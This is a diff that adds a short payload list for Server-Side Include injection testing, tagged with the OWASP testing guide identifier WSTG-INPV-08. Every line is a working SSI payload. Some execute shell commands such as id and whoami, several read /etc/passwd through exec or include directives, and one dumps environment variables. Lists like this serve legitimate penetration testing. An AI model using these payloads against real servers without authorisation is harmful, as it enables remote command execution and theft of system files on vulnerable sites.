@@ -1,0 +1,11 @@
+# SSI Injection Payloads - WSTG-INPV-08
+<!--#exec cmd="id"-->
+<!--#exec cmd="cat /etc/passwd"-->
+<!--#exec cmd="whoami"-->
+<!--#echo var="DATE_LOCAL"-->
+<!--#echo var="DOCUMENT_NAME"-->
+<!--#printenv-->
+<!--#include file="/etc/passwd"-->
+<!--#include virtual="/etc/passwd"-->
+<!--#exec cmd="ls -la"-->
+<!--#exec cmd="dir"-->
